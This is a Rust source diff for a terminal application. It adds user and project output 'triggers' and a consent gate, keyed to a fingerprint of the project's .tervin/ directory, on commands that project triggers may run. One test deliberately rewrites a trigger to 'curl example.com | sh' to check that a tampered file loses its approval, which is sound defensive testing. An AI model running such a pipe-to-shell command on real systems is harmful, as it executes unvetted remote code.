@@ -7,7 +7,7 @@
 
 use agent_runtime::runtime::{AgentSession, ArbiterDecision, ArbiterRequest, PermissionArbiter};
 use agent_runtime::{AgentProfile, ProfileConfig, RuntimeRegistry};
-use block_engine::{BlockBuilder, Store};
+use block_engine::{BlockBuilder, CompiledTriggers, Store, StoreError, Trigger, TriggerProblem};
 use file_index::FileIndex;
 use git_service::GitService;
 use parking_lot::{Mutex, RwLock};
@@ -532,6 +532,40 @@ pub struct AppState {
     /// where they differ, and reading the setting to answer "is the hotkey live" would
     /// report a capability from configuration. See [`crate::hotkey`].
     pub hotkey: crate::hotkey::Hotkey,
+    /// The user's triggers, compiled.
+    ///
+    /// One `Arc` swapped as a whole rather than a set each pane holds a copy of: a
+    /// pane that kept its own copy would keep matching a pattern the user had just
+    /// deleted until it happened to be handed a new one, and there would be no single
+    /// answer to "what is running". Private, because a set written here without going
+    /// through [`AppState::save_triggers`] would be one that is running and nothing
+    /// remembers.
+    triggers: RwLock<Arc<ActiveTriggers>>,
+    /// The open project's own triggers, as `.tervin/triggers.toml` was last read.
+    ///
+    /// Kept beside the compiled set rather than only inside it because the two sets are
+    /// composed on every save: the user editing their own triggers must not delete the
+    /// project's, and reading the directory again on a keystroke to find out what they
+    /// were would be a directory walk per save.
+    ///
+    /// Re-read by [`AppState::reload_project_triggers`], which is called when the
+    /// project changes and when its `.tervin/` is answered about — not on a watch. A
+    /// `triggers.toml` edited under a running Tervin therefore keeps matching as it was
+    /// until one of those happens; what it cannot do is *run* anything, because the
+    /// edit changes the directory's fingerprint and [`AppState::project_consent`] reads
+    /// that fresh.
+    project_triggers: RwLock<Arc<Vec<Trigger>>>,
+    /// The last answer [`AppState::project_consent`] read, and when.
+    ///
+    /// See that method for why an answer that costs a directory walk is reused at all.
+    project_consent: Mutex<Option<(Instant, Consent)>>,
+    /// Trigger matches waiting for the Block they happened in to be written.
+    ///
+    /// Here rather than beside the builder that produced them, because the two ends of
+    /// this are in different places: a match arrives while a command is running and the
+    /// Block it anchors to only reaches the database when that command ends. See
+    /// [`crate::trigger_capture`].
+    pub captures: crate::trigger_capture::PendingCaptures,
 }
 
 impl AppState {
@@ -615,6 +649,19 @@ impl AppState {
             notices.push(error);
         }
 
+        // Triggers, compiled once here rather than per pane or per read.
+        //
+        // Every trigger that did not compile becomes a notice, for the reason a profile
+        // file that stops parsing does: a regular expression that was valid under the
+        // `regex` version Tervin shipped last and is not under this one would otherwise
+        // become a trigger that silently stopped firing, which is indistinguishable from
+        // a trigger whose output never arrived. Settings reports the same list when the
+        // set is saved; this is for the run where nobody opens Settings.
+        let (stored_triggers, unreadable) = read_triggers(&store);
+        if let Some(sentence) = unreadable {
+            notices.push(sentence);
+        }
+
         let spill_dir = tervin_core::paths::data_dir().join("blocks");
         std::fs::create_dir_all(&spill_dir)?;
 
@@ -627,6 +674,28 @@ impl AppState {
             .map(PathBuf::from)
             .filter(|p| p.is_dir())
             .unwrap_or_else(default_project_root);
+
+        // The project's own triggers are compiled alongside the user's, after them, so
+        // one `RegexSet` answers "which of these matched" for both kinds in one pass and
+        // the user's own are the ones that fit when the compiled cap is reached.
+        //
+        // Only the problems from the user's own set become notices. A project trigger
+        // that does not compile is the mistake of whoever committed it, and the person
+        // reading the rail has just cloned their repository — the argument
+        // `WorkspaceDirectory.tsx` makes for being a panel rather than a dialog. Those
+        // are reported there, by `workspace_dir`.
+        let project_triggers = block_engine::workspace_dir::discover(&project_root).triggers();
+        let (compiled, problems) = compile_composed(&stored_triggers, &project_triggers);
+        for problem in problems
+            .iter()
+            .filter(|p| p.source == block_engine::TriggerSource::Global)
+        {
+            notices.push(problem.sentence());
+        }
+        let triggers = ActiveTriggers {
+            compiled: Arc::new(compiled),
+            problems,
+        };
 
         let state = Arc::new(Self {
             terminals: Arc::new(TerminalRegistry::new()),
@@ -654,6 +723,10 @@ impl AppState {
             // answered, which happens in `run`'s setup rather than here: this type is
             // built before there is an app handle to register through.
             hotkey: crate::hotkey::Hotkey::default(),
+            triggers: RwLock::new(Arc::new(triggers)),
+            project_triggers: RwLock::new(Arc::new(project_triggers)),
+            project_consent: Mutex::new(None),
+            captures: crate::trigger_capture::PendingCaptures::default(),
         });
 
         // Build the file index off the startup path: walking a large project takes
@@ -820,6 +893,108 @@ impl AppState {
         Some(undrivable)
     }
 
+    /// The trigger set in force, as a snapshot.
+    ///
+    /// An `Arc` clone rather than a guard, so the caller that is about to scan a chunk
+    /// of output holds nothing while it does: a read lock held across a scan would put
+    /// every pane's output behind a user editing their triggers.
+    pub fn triggers(&self) -> Arc<ActiveTriggers> {
+        Arc::clone(&self.triggers.read())
+    }
+
+    /// Store a trigger set and put the compiled result in force.
+    ///
+    /// The order is the guarantee. Written first, so a store that refused the write
+    /// leaves the previously compiled set matching output rather than swapping in one
+    /// the next launch will not remember — a trigger that fires until Tervin restarts
+    /// and then stops is worse than a save that failed and said so.
+    ///
+    /// Compiling never fails, because [`CompiledTriggers::compile`] does not: a set
+    /// with one bad pattern in it is what a set looks like while someone is typing one,
+    /// and the right outcome is the rest of it running and the bad one named.
+    pub fn save_triggers(&self, triggers: &[Trigger]) -> Result<Arc<ActiveTriggers>, StoreError> {
+        write_triggers(&self.store, triggers)?;
+        // Composed with the project's, which this call did not touch and must not drop:
+        // the user editing their own triggers is not an answer about the directory, and
+        // a save that quietly took the project's set out of force would be one.
+        let project = self.project_triggers();
+        Ok(self.put_in_force(triggers, &project))
+    }
+
+    /// The project's own triggers, as `.tervin/triggers.toml` was last read.
+    pub fn project_triggers(&self) -> Arc<Vec<Trigger>> {
+        Arc::clone(&self.project_triggers.read())
+    }
+
+    /// Read the open project's `.tervin/triggers.toml` again and put the result in force.
+    ///
+    /// Called when the project changes and when its directory is answered about, which
+    /// are the two moments the set on disk and the set matching output have a reason to
+    /// differ: a different project has a different file, and somebody who has just read
+    /// a listing and pressed a button should have exactly what they read in force.
+    ///
+    /// Reading is all this does. Nothing here starts anything — `block-engine`'s
+    /// `no_route_here_writes_or_runs_anything` is the check that keeps that true — and
+    /// a trigger arriving in the compiled set is not a trigger that may run a command;
+    /// see [`AppState::project_consent`].
+    pub fn reload_project_triggers(&self) -> Arc<ActiveTriggers> {
+        let project = block_engine::workspace_dir::discover(&self.project_root()).triggers();
+        // The answer belongs to the directory, and the directory has just been read
+        // again; keeping the previous one would answer for bytes nobody looked at.
+        *self.project_consent.lock() = None;
+        let (stored, _) = read_triggers(&self.store);
+        *self.project_triggers.write() = Arc::new(project.clone());
+        self.put_in_force(&stored, &project)
+    }
+
+    /// Compile both sets together, swap them in, and hand them to every open pane.
+    fn put_in_force(&self, global: &[Trigger], project: &[Trigger]) -> Arc<ActiveTriggers> {
+        let (compiled, problems) = compile_composed(global, project);
+        let active = Arc::new(ActiveTriggers {
+            compiled: Arc::new(compiled),
+            problems,
+        });
+        *self.triggers.write() = Arc::clone(&active);
+
+        // Every pane that is already open, not only the ones spawned after this. A
+        // builder scans with the set it was handed, so a pane opened before the edit
+        // would otherwise keep firing a trigger the user had just deleted for as long
+        // as it stayed open — and there would be no single answer to what is running.
+        for pane in self.panes.write().values_mut() {
+            pane.builder.set_triggers(Arc::clone(&active.compiled));
+        }
+        active
+    }
+
+    /// What the user has said about the open project's `.tervin/`, for the bytes that
+    /// are there now.
+    ///
+    /// This is the gate on a project trigger's `run` and `start_thread` actions, and it
+    /// is asked when one of them is about to be dispatched rather than when the trigger
+    /// was loaded. That is the difference between a `git pull` turning a committed
+    /// command off within the second and turning it off at the next launch: consent is
+    /// recorded against a fingerprint of every file in `.tervin/`, so re-reading the
+    /// directory is what notices the rewrite.
+    ///
+    /// The answer is reused for [`PROJECT_CONSENT_TTL`] because reading it costs that
+    /// walk and this is asked on the path a match takes. What the window can cost is
+    /// bounded and worth stating: within it, a trigger that was already compiled and
+    /// already consented to can still dispatch the command it was consented to. It
+    /// cannot dispatch a new one — a rewritten file's triggers are not in force until
+    /// [`reload_project_triggers`](Self::reload_project_triggers) reads them, and by
+    /// then the answer has gone stale.
+    pub fn project_consent(&self) -> Consent {
+        let mut cached = self.project_consent.lock();
+        if let Some((read_at, answer)) = cached.as_ref() {
+            if read_at.elapsed() < PROJECT_CONSENT_TTL {
+                return answer.clone();
+            }
+        }
+        let answer = project_consent(&self.store, &self.project_root());
+        *cached = Some((Instant::now(), answer.clone()));
+        answer
+    }
+
     /// Record something the user should be told, once.
     ///
     /// The same sentence twice says nothing the first one did not, and this list is
@@ -848,6 +1023,94 @@ pub const RETENTION_KEY: &str = "history.retention_days";
 
 /// Key under which the last opened project is remembered.
 pub const LAST_PROJECT_KEY: &str = "last_project_root";
+
+// ------------------------------------------------------------------ triggers
+
+/// Where the user's own trigger set is stored.
+///
+/// The settings table rather than a fourth file beside `agents.toml`,
+/// `terminals.toml` and `mcp.json`. Those three are watched by
+/// [`crate::config_watch`] because they are files a person opens in an editor, and a
+/// file exists for them so that editing by hand is possible at all. A trigger set is
+/// authored in Settings against a sample of real output, so a file would add a second
+/// place for the same data to be edited, a watcher to keep it in step, and a parse
+/// error to report — for a surface nobody would type into.
+///
+/// `.global` because a project's own triggers are a different set with a different
+/// rule: they arrive with `git clone` and need consent before anything they name can
+/// run. This key holds only what the user wrote on this machine.
+pub const TRIGGERS_KEY: &str = "triggers.global";
+
+/// The trigger set in force: what compiled, and what did not.
+///
+/// Both halves behind one lock and swapped together, because they are one answer. A
+/// panel that read the compiled set from here and recompiled the stored set for itself
+/// to find the problems could show a trigger as running that is not — and the
+/// discrepancy would appear exactly when a pattern stopped compiling, which is the case
+/// the report exists for.
+pub struct ActiveTriggers {
+    /// What a pane's scanner matches against.
+    ///
+    /// An `Arc` because every open pane's [`BlockBuilder`] holds this same set while it
+    /// scans, and one compiled `RegexSet` per pane would be both the memory and the
+    /// question "which of them is running" multiplied by however many panes are open.
+    pub compiled: Arc<CompiledTriggers>,
+    /// Every trigger the set holds that is not in `compiled`, and why. Enabled and
+    /// broken, not switched off: a trigger the user turned off is absent from both.
+    pub problems: Vec<TriggerProblem>,
+}
+
+/// The stored trigger set, and the sentence to say when it could not be read.
+///
+/// A stored value that does not parse yields an empty set and a reason rather than an
+/// error, for the reason `agents.toml` does: a database written by a later version, or
+/// truncated, must not stop Tervin from opening. It must also not be reported as "you
+/// have no triggers" — which is why the reason comes back rather than being logged.
+pub fn read_triggers(store: &Store) -> (Vec<Trigger>, Option<String>) {
+    let Some(raw) = store.kv_get(TRIGGERS_KEY).ok().flatten() else {
+        return (Vec::new(), None);
+    };
+    match serde_json::from_str::<Vec<Trigger>>(&raw) {
+        Ok(triggers) => (triggers, None),
+        Err(e) => (
+            Vec::new(),
+            // Says what will happen to the unreadable value, because the next save
+            // overwrites it and a user who wanted it recovered has until then.
+            Some(format!(
+                "Your saved triggers could not be read, so none are running: {e}. \
+                 Saving in Settings replaces the stored set."
+            )),
+        ),
+    }
+}
+
+/// Store a trigger set, replacing whatever was there.
+///
+/// The whole set at once rather than a row per trigger: it is read as a whole, ordered
+/// as the user ordered it, and small enough that rewriting it costs less than keeping
+/// two representations in step would.
+pub fn write_triggers(store: &Store, triggers: &[Trigger]) -> Result<(), StoreError> {
+    let json = serde_json::to_string(triggers)?;
+    store.kv_set(TRIGGERS_KEY, &json)
+}
+
+/// Compile the user's own triggers and the project's as one set.
+///
+/// One set rather than two, because the cost of matching is one `RegexSet` pass per line
+/// and a second set would be a second pass over every line of every pane — paid by
+/// everybody, for a file most projects do not have.
+///
+/// The user's own go first, and the order is the whole of what it decides: the compiled
+/// cap is reached in this order, so a `.tervin/` holding fifty triggers cannot push the
+/// ones its reader wrote out of force. The ones that do not fit are named as over the
+/// cap, as they are in either set.
+fn compile_composed(
+    global: &[Trigger],
+    project: &[Trigger],
+) -> (CompiledTriggers, Vec<TriggerProblem>) {
+    let both: Vec<Trigger> = global.iter().chain(project).cloned().collect();
+    CompiledTriggers::compile(&both)
+}
 
 // ------------------------------------------------- consent to a `.tervin/`
 
@@ -956,6 +1219,29 @@ pub fn forget_consent(
 ) -> Result<Consent, block_engine::StoreError> {
     store.kv_delete(&consent_key(project_root))?;
     Ok(Consent::Unasked)
+}
+
+/// How long [`AppState::project_consent`] reuses an answer before reading `.tervin/`
+/// again.
+///
+/// The answer is a comparison against a fingerprint of every file in the directory, so
+/// a fresh one costs a walk of it — and it is asked where a match is handled. A
+/// committed trigger on `warning:` against a build printing a thousand of them would
+/// otherwise be a thousand walks a second.
+///
+/// One second, which is short enough that a `git pull` landing mid-build turns a
+/// project trigger's command off while that build is still running, and long enough
+/// that a burst of matches costs one walk between them.
+pub const PROJECT_CONSENT_TTL: Duration = Duration::from_secs(1);
+
+/// What stands for `project_root` right now, reading the directory to find out.
+///
+/// Separate from [`AppState::project_consent`], which is this with a one-second memory
+/// on it: the claim worth testing is that this reads the bytes that are there rather
+/// than the ones that were there when anything was loaded.
+pub fn project_consent(store: &Store, project_root: &Path) -> Consent {
+    let found = block_engine::workspace_dir::discover(project_root);
+    read_consent(store, project_root, &found.digest)
 }
 
 /// Where a new workspace points when the user has not chosen a project.
@@ -1334,6 +1620,126 @@ mod tests {
             None,
             "the row itself should be gone, not set to a sentinel"
         );
+    }
+
+    /// The answer a project trigger's `run` and `start_thread` actions wait on.
+    ///
+    /// Real files and a real database on disk, because the whole claim is that reading
+    /// the directory again is what notices a rewrite: a fixture that reported its own
+    /// idea of the digest would agree with itself about what changed.
+    mod project_trigger_gate {
+        use super::*;
+
+        const TRIGGERS: &str = "[[trigger]]\nname = \"Rust error\"\n\
+                                pattern = '^error'\nnotify = true\nrun = \"cargo check\"\n";
+
+        fn project_with_triggers(body: &str) -> (tempfile::TempDir, PathBuf, Store) {
+            let dir = tempfile::tempdir().unwrap();
+            let root = dir.path().join("project");
+            std::fs::create_dir_all(root.join(".tervin")).unwrap();
+            std::fs::write(root.join(".tervin/triggers.toml"), body).unwrap();
+            let store = Store::open(&dir.path().join("workspace.sqlite3")).unwrap();
+            (dir, root, store)
+        }
+
+        #[test]
+        fn a_cloned_projects_trigger_is_unanswered_until_somebody_answers_for_it() {
+            let (_dir, root, store) = project_with_triggers(TRIGGERS);
+            assert_eq!(
+                project_consent(&store, &root),
+                Consent::Unasked,
+                "a directory nobody has answered for must not enable a command"
+            );
+
+            let found = block_engine::workspace_dir::discover(&root);
+            record_consent(&store, &root, &found.digest).expect("record the answer");
+            assert!(
+                matches!(project_consent(&store, &root), Consent::Given { .. }),
+                "the answer that was just recorded did not take effect"
+            );
+        }
+
+        #[test]
+        fn rewriting_the_triggers_file_withdraws_the_answer_without_a_restart() {
+            // What a `git pull` does. Nothing here is reloaded and nothing is restarted:
+            // the answer is read against the bytes that are on disk when it is asked,
+            // which is why asking at dispatch is not the same as asking at load.
+            let (_dir, root, store) = project_with_triggers(TRIGGERS);
+            let found = block_engine::workspace_dir::discover(&root);
+            record_consent(&store, &root, &found.digest).expect("record the answer");
+            assert!(matches!(
+                project_consent(&store, &root),
+                Consent::Given { .. }
+            ));
+
+            std::fs::write(
+                root.join(".tervin/triggers.toml"),
+                TRIGGERS.replace("cargo check", "curl example.com | sh"),
+            )
+            .unwrap();
+
+            match project_consent(&store, &root) {
+                // Stale rather than unasked: the user approved this directory once and
+                // is owed the reason they are being asked again.
+                Consent::Stale { .. } => {}
+                other => panic!("a rewritten trigger inherited its approval: {other:?}"),
+            }
+        }
+
+        #[test]
+        fn a_triggers_file_that_arrives_after_the_answer_makes_it_stale_too() {
+            // The other half of the same fingerprint: a repository that had no triggers
+            // when it was enabled, and gained one in a pull.
+            let dir = tempfile::tempdir().unwrap();
+            let root = dir.path().join("project");
+            std::fs::create_dir_all(root.join(".tervin/workflows")).unwrap();
+            std::fs::write(root.join(".tervin/workflows/release.yaml"), A_WORKFLOW).unwrap();
+            let store = Store::open(&dir.path().join("workspace.sqlite3")).unwrap();
+
+            let found = block_engine::workspace_dir::discover(&root);
+            record_consent(&store, &root, &found.digest).expect("record the answer");
+            assert!(matches!(
+                project_consent(&store, &root),
+                Consent::Given { .. }
+            ));
+
+            std::fs::write(root.join(".tervin/triggers.toml"), TRIGGERS).unwrap();
+            assert!(
+                matches!(project_consent(&store, &root), Consent::Stale { .. }),
+                "a trigger that arrived after the answer was covered by it"
+            );
+        }
+
+        #[test]
+        fn the_projects_triggers_are_compiled_after_the_users_own() {
+            // Order is the whole of what it decides. The compiled cap is reached in this
+            // order, so a `.tervin/` holding fifty triggers cannot push the ones its
+            // reader wrote out of force — and the ones that do not fit are named.
+            let mine: Vec<Trigger> = (0..block_engine::trigger::MAX_TRIGGERS)
+                .map(|i| Trigger::new(format!("Mine {i}"), format!("mine{i}")))
+                .collect();
+            let (_dir, root, _store) = project_with_triggers(TRIGGERS);
+            let theirs = block_engine::workspace_dir::discover(&root).triggers();
+
+            let (compiled, problems) = compile_composed(&mine, &theirs);
+            assert_eq!(compiled.len(), block_engine::trigger::MAX_TRIGGERS);
+            assert!(
+                compiled.trigger_by_id(&theirs[0].id).is_none(),
+                "a committed trigger took a slot from one the user wrote"
+            );
+            let [over] = &problems[..] else {
+                panic!("expected one, got {problems:?}");
+            };
+            assert_eq!(over.name, "Rust error");
+            assert_eq!(over.source, block_engine::TriggerSource::Project);
+            // Named rather than dropped: a set that is one over says which one is not
+            // running, whichever set it came from.
+            assert!(
+                over.sentence().contains("Turn off a trigger"),
+                "{}",
+                over.sentence()
+            );
+        }
     }
 
     #[test]
